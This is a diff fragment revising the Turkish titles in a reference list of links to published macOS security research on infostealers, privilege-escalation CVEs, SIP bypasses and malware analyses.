+- [1] [Pentest Partners - 2025, bilgi hırsızlığı yazılımlarının yılı](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
+- [2] [CVE-2024-30165: macOS için AWS Client VPN'de yerel ayrıcalık yükseltme](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
+- [3] [CVE-2024-27822: macOS PackageKit ayrıcalık yükseltmesi](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
 - [4] [TRAVERTINE: CVE-2025-24118](https://jprx.io/cve-2025-24118/)
-- [5] [Microsoft "Migraine" SIP bypass (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
-- [6] [Trellix Advanced Research Center - macOS ve iOS'ta yeni bir yetki yükseltme hata sınıfı (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
-- [7] [LaunchDaemon Hijacking: güvenli olmayan klasör izinleri üzerinden yetki yükseltme ve kalıcılık](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
-- [8] [macOS'ta .localized dizini üzerinden LPE](https://theevilbit.github.io/posts/localized/)
-- [9] [Jamf Threat Labs - PamStealer: pano yöneticisi uygulaması gibi görünen macOS zararlısı](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
+- [5] [Microsoft "Migraine" SIP atlatması (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
+- [6] [Trellix Advanced Research Center - macOS ve iOS'ta yeni bir ayrıcalık yükseltme hatası sınıfı (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
+- [7] [LaunchDaemon'ın ele geçirilmesi: güvenli olmayan klasör izinleri üzerinden ayrıcalık yükseltme ve kalıcılık](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
+- [8] [.localized dizini üzerinden macOS'te yerel ayrıcalık yükseltme](https://theevilbit.github.io/posts/localized/)
+- [9] [Jamf Threat Labs - PamStealer: pano yöneticisi uygulaması gibi görünen macOS zararlı yazılımı](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
 - [10] [Kaspersky Securelist - MacSync mercek altında](https://securelist.com/macsync-new-version/121383/)
